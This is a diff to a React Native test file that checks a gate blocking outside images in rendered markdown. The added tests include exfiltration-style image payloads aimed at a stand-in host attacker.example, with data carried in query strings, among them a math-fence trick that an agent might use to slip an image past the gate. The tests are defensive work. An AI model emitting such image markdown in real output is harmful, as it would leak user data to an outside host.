@@ -6,6 +6,12 @@ import { describe, expect, it, vi } from "vite-plus/test";
 import { HOSTILE_IMAGE_FORMS, markdownRequests } from "./kinMarkdownImages.testkit";
 
 type Props = { readonly children?: ReactNode } & Record<string, unknown>;
+type AlertButton = { readonly text: string; readonly onPress?: () => void };
+
+const phone = vi.hoisted(() => ({
+  mathRenderingEnabled: false,
+  alerts: [] as Array<{ title: string; message: string; buttons: ReadonlyArray<AlertButton> }>,
+}));
 
 vi.mock("react-native", () => {
   const box = ({ children, accessibilityRole, accessibilityLabel, accessibilityHint }: Props) => (
@@ -21,6 +27,11 @@ vi.mock("react-native", () => {
     Platform: { OS: "ios", select: (choices: { ios?: unknown }) => choices.ios },
     StyleSheet: { hairlineWidth: 1, flatten: () => ({}), create: <T,>(styles: T) => styles },
     Share: { share: () => {} },
+    Alert: {
+      alert: (title: string, message: string, buttons: ReadonlyArray<AlertButton>) => {
+        phone.alerts.push({ title, message, buttons });
+      },
+    },
     useWindowDimensions: () => ({ width: 390, height: 844, fontScale: 1 }),
     View: box,
     Text: box,
@@ -43,7 +54,10 @@ vi.mock("react-native-enriched-markdown", async () => {
   return { EnrichedMarkdownText: FakeEnrichedMarkdownText };
 });
 vi.mock("../settings/appearance/AppearancePreferencesProvider", () => ({
-  useAppearancePreferences: () => ({ themeAppearance: "light", mathRenderingEnabled: false }),
+  useAppearancePreferences: () => ({
+    themeAppearance: "light",
+    mathRenderingEnabled: phone.mathRenderingEnabled,
+  }),
 }));
 vi.mock("../../components/ui/Menu", () => ({ Menu: ({ children }: Props) => children }));
 vi.mock("../../components/ui/Dialog", () => ({}));
@@ -106,6 +120,8 @@ describe("outside pictures on the phone", () => {
       expect(markdownRequests).toEqual([]);
       const shown = card(screen.container, alt);
       expect(shown?.textContent).toContain("Tap to load from attacker.example");
+      // The whole address, what it would carry included, before anything loads.
+      expect(shown?.textContent).toContain(form.match(/https:\/\/\S+?(?=\)|$)/m)?.[0]);
       expect(shown?.getAttribute("aria-description")).toBe("Loads it from attacker.example");
     },
   );
@@ -150,5 +166,58 @@ describe("outside pictures on the phone", () => {
     );
     await act(async () => {});
     expect(markdownRequests).toEqual(["/api/assets/ab12", "docs/diagram.png"]);
+  });
+
+  it("a math block an agent closes early can't slip a picture past the gate", async () => {
+    phone.mathRenderingEnabled = true;
+    try {
+      using screen = await draw(
+        <SelectableMarkdownText
+          markdown={[
+            "```math",
+            "x",
+            "$$",
+            "![a[b]](https://attacker.example/m.png?d=secret)",
+            "$$",
+            "```",
+          ].join("\n")}
+          textStyle={{} as never}
+        />,
+      );
+      await act(async () => {});
+      // The fence's own view drew the image, and asked the gate, which answered "nothing".
+      expect(
+        screen.container.querySelector(
+          '[data-image-placeholder^="https://attacker.example/m.png"]',
+        ),
+      ).not.toBeNull();
+      expect(markdownRequests).toEqual([]);
+    } finally {
+      phone.mathRenderingEnabled = false;
+    }
+  });
+
+  it("tapping an outside picture's placeholder asks first, showing the whole address", async () => {
+    phone.alerts.length = 0;
+    const opened: Array<string> = [];
+    using screen = await draw(
+      <SelectableMarkdownText
+        markdown="See ![chart](https:/attacker.example/i.png?d=5) and ![own](docs/a.png)."
+        textStyle={{} as never}
+        onImagePress={(href) => opened.push(href)}
+      />,
+    );
+    const placeholder = (url: string) =>
+      screen.container.querySelector<HTMLElement>(`[data-image-placeholder="${url}"]`)!;
+    await act(async () => placeholder("https:/attacker.example/i.png?d=5").click());
+    expect(opened).toEqual([]);
+    expect(phone.alerts.map(({ message }) => message)).toEqual([
+      "https://attacker.example/i.png?d=5",
+    ]);
+    await act(async () => phone.alerts[0]!.buttons.find(({ text }) => text === "Load")!.onPress!());
+    expect(opened).toEqual(["https:/attacker.example/i.png?d=5"]);
+    await act(async () => placeholder("docs/a.png").click());
+    expect(opened).toEqual(["https:/attacker.example/i.png?d=5", "docs/a.png"]);
+    expect(markdownRequests).toEqual(["docs/a.png"]);
   });
 });
